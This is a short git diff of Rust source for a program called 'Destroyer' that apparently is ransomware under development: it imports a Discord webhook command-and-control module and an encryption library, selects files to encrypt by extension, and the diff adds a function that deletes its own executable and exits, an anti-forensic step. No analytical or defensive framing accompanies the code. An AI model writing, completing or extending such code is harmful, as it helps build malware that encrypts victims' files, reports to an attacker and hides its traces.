@@ -4,9 +4,9 @@ mod c2;
 mod pkg;
 use c2::discord::DiscordWebhook;
 use destroyer::c2::discord;
-use fluxencrypt::keys::private_key;
+use fluxencrypt::{env, keys::private_key};
 use rand;
-use std::path::{Path, PathBuf};
+use std::{fs, os::unix::process, path::{Path, PathBuf}, process::exit};
 // use fluxencrypt::{Config, HybridCipher, env};
 // use fluxencrypt::keys::{KeyPair, private_key, public_key};
 
@@ -32,7 +32,15 @@ impl Destroyer {
         })
     }
 
-    fn self_removing() {}
+    fn already_effected() -> bool {
+        false
+    }
+
+    fn self_removing() -> Result<(), String> {
+        let current_exe = std::env::current_exe().map_err(|e| format!("Cannot find current executable: {e}"))?;
+        std::fs::remove_file(&current_exe).map_err(|e| format!("Cannot remove executable: {e}"))?;
+        std::process::exit(1);
+    }
 
     fn should_encrypt(path: &Path, blacklist: &[String]) -> bool {
         let Some(ext) = path.extension().and_then(|e| e.to_str()) else {
